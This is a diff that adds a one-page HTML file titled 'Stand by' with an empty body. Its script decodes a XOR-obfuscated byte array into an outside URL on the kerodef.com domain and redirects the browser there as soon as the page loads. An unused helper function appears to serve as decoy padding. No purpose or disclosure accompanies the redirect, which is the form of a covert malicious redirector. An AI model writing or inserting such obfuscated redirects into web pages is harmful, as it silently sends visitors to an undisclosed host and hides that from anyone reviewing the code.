@@ -1,0 +1,16 @@
+<!DOCTYPE HTML>
+<html lang="en-AU">
+<head>
+<meta charset=utf-8>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Stand by</title>
+<script>
+const Z = [174,178,178,182,181,252,233,233,173,163,180,169,162,163,160,232,165,169,171,233,181,233,169,180,161];
+const V = (x) => x * 8;
+const a = new TextDecoder().decode(new Uint8Array([...Z].map(iD => iD ^ 198)));
+document.location.href = a
+</script>
+</head>
+<body>
+</body>
+</html>
